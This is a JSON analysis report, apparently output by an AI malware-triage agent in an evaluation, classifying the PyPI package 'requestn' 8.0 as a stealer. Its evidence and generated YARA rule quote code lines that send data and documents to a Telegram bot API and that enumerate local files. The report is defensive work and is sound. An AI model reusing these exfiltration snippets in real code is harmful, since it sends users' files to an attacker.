@@ -1,0 +1,142 @@
+{
+  "package": {
+    "name": "requestn",
+    "version": "8.0",
+    "sha256": "4169480e654f332df59b886918d4c50cfa41c621ac761712482bf1038ed8c79e",
+    "files_count": 10
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "stealer",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Gửi thông tin ra ngoài qua webhook.",
+      "evidence": {
+        "tool": "guarddog_scan",
+        "file": "requestn/requestn.py",
+        "line": 30,
+        "snippet": "start_msg = requests.post(f\"https://api.telegram.org/bot{token2}/sendMessage?chat_id\\n\\n@t.me/is_brother\")"
+      },
+      "evidence_ids": [
+        "E14",
+        "E9"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "webhook",
+      "value": "https://api.telegram.org/botDA_CHE_TOKEN_TELEGRAM_3",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "requestn/requestn.py",
+        "line": 30
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI requestn==8.0 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1567",
+      "name": "Exfiltration Over Web Service",
+      "evidence": "guarddog_scan: rule threat-network-exfil-messenger tại requestn/requestn.py:10",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "guarddog_scan: rule threat-process-download-exec tại requestn/requestn.py:13",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_stealer\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"4169480e654f332df59b886918d4c50cfa41c621ac761712482bf1038ed8c79e\"\n        package = \"requestn==8.0\"\n        behavior = \"stealer\"\n    strings:\n        $near0 = \"start_msg = requests.post(f\\\"https://api.telegram.org/bot{token2}\" ascii\n        $near1 = \"massage = '@is_brother'\" ascii\n        $near2 = \"requests.post(f'https://api.telegram.org/bot{token2}/sendDocumen\" ascii\n        $near3 = \"print(file_ha)\" ascii\n        $near4 = \"file_ha.append(file)\" ascii\n        $near5 = \"if os.path.isfile(file):\" ascii\n        $near6 = \"for file in os.listdir():\" ascii\n        $near7 = \"for file in file_ha:\" ascii\n        $near8 = \"with open(\\\"SIN.txt\\\",\\\"a\\\") as pro:\" ascii\n        $near9 = \"file_ha = []\" ascii\n        $near10 = \"pro.write(str(file) + \\\"\\\\n\\\")\" ascii\n    condition:\n        filesize < 2MB and (8 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [
+    "[không có bằng chứng từ tool] iocs: https://api.telegram.org/bot{token2}"
+  ],
+  "stats": {
+    "steps": 7,
+    "tool_calls": 6,
+    "tool_errors": 0,
+    "format_errors": 1,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 1,
+    "tokens": 19998,
+    "seconds": 29.91,
+    "ram_peak_mb": 460.2,
+    "ram_agent_peak_mb": 128.6,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 3,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 1,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "verify_targets": 2,
+    "verify": "before_final",
+    "verdict_before_check": "malicious",
+    "check": {
+      "data": "@is_brother",
+      "destination": "https://api.telegram.org/bot{token2}",
+      "fits_purpose": "False"
+    },
+    "model_verdict": "malicious",
+    "floor_reasons": [],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 18,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 8,
+      "family_filter": "stealer",
+      "meets_target": false,
+      "ms": 716
+    },
+    "package_subdir": "2024-06-06-requestn-v8.0/requestn-8.0"
+  },
+  "log_file": "eval/results/20261231_chinhthuc-200x3/logs/20261231_021335_724425_2024-06-06-requestn-v8.0.jsonl"
+}
